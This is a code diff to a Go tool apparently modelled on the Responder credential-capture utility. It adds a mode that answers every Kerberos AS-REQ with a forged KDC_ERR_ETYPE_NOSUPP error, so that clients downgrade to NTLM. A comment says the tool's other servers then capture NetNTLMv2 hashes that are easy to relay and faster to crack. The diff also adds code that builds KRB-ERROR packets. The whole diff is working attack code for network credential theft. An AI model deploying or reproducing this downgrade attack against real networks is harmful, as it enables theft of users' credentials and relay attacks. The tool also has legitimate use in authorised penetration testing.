@@ -12,6 +12,12 @@ import (
 	"go-responder/internal/core"
 )
 
+// Kerberos error codes (RFC 4120 §7.5.9).
+const (
+	kdcErrPreauthRequired = 25
+	kdcErrEtypeNosupp     = 14
+)
+
 const (
 	asReqTag  = 10
 	tgsReqTag = 12
@@ -39,7 +45,9 @@ func serveKerberosUDP(ifaceIP net.IP) {
 		}
 		pkt := make([]byte, n)
 		copy(pkt, buf[:n])
-		go handleKerberosPacket(pkt, src)
+		go handleKerberosPacket(pkt, src, func(resp []byte) {
+			conn.WriteTo(resp, src)
+		})
 	}
 }
 
@@ -69,12 +77,17 @@ func serveKerberosTCP(ifaceIP net.IP) {
 			if _, err := io.ReadFull(c, pkt); err != nil {
 				return
 			}
-			handleKerberosPacket(pkt, c.RemoteAddr())
+			handleKerberosPacket(pkt, c.RemoteAddr(), func(resp []byte) {
+				lenBuf := make([]byte, 4)
+				binary.BigEndian.PutUint32(lenBuf, uint32(len(resp)))
+				c.Write(lenBuf)
+				c.Write(resp)
+			})
 		}(c)
 	}
 }
 
-func handleKerberosPacket(pkt []byte, src net.Addr) {
+func handleKerberosPacket(pkt []byte, src net.Addr, reply func([]byte)) {
 	if len(pkt) < 4 {
 		return
 	}
@@ -114,6 +127,19 @@ func handleKerberosPacket(pkt []byte, src net.Addr) {
 		core.LogVerbose("Kerberos: %s from %s - realm=%s principal=%s", msgType, src, realm, principal)
 	} else {
 		core.LogVerbose("Kerberos: %s from %s (could not extract principal)", msgType, src)
+	}
+
+	// FORCE_NTLM mode: refuse every AS-REQ with KDC_ERR_ETYPE_NOSUPP so the
+	// client abandons Kerberos and falls back to NTLM, which our SMB/HTTP/
+	// etc. servers then capture as NetNTLMv2 (relay-friendly, faster to
+	// crack than a Kerberos AS-REP/AS-REQ hash).
+	if core.KerberosForceNTLM && appTag == asReqTag && reply != nil {
+		if realm == "" {
+			realm = core.SessionDomain
+		}
+		reply(buildKRBError(kdcErrEtypeNosupp, realm))
+		core.LogVerbose("Kerberos: sent KDC_ERR_ETYPE_NOSUPP to %s - forcing NTLM fallback", src)
+		return
 	}
 
 	srcStr := ""
@@ -176,6 +202,36 @@ func parseEncryptedData(data []byte) (etype int, cipher []byte, ok bool) {
 		}
 	}
 	return etype, cipher, len(cipher) > 0
+}
+
+// buildKRBError builds a minimal KRB-ERROR message (RFC 4120 §5.9.1),
+// APPLICATION tag 30, with only the fields clients actually need to accept
+// it: pvno, msg-type, stime/susec, error-code, realm and sname. Reuses the
+// generic BER/DER TLV helpers from snmp.go.
+func buildKRBError(errorCode int, realm string) []byte {
+	now := time.Now().UTC()
+	timeStr := now.Format("20060102150405") + "Z"
+	susec := now.Nanosecond() / 1000
+
+	pvno := berTLV(0xa0, berInt(5))
+	msgType := berTLV(0xa1, berInt(30))
+	stime := berTLV(0xa4, berTLV(0x18, []byte(timeStr))) // KerberosTime = GeneralizedTime
+	susecField := berTLV(0xa5, berInt(int64(susec)))
+	errField := berTLV(0xa6, berInt(int64(errorCode)))
+	realmField := berTLV(0xa9, berTLV(0x1b, []byte(realm))) // Realm = GeneralString
+
+	nameStringSeq := berSeq(
+		berTLV(0x1b, []byte("krbtgt")),
+		berTLV(0x1b, []byte(realm)),
+	)
+	principalSeq := berSeq(
+		berTLV(0xa0, berInt(2)), // name-type: KRB_NT_SRV_INST
+		berTLV(0xa1, nameStringSeq),
+	)
+	snameField := berTLV(0xaa, principalSeq)
+
+	inner := concat(pvno, msgType, stime, susecField, errField, realmField, snameField)
+	return berTLV(0x7e, berSeq(inner)) // [APPLICATION 30] SEQUENCE
 }
 
 type paDataEntry struct {
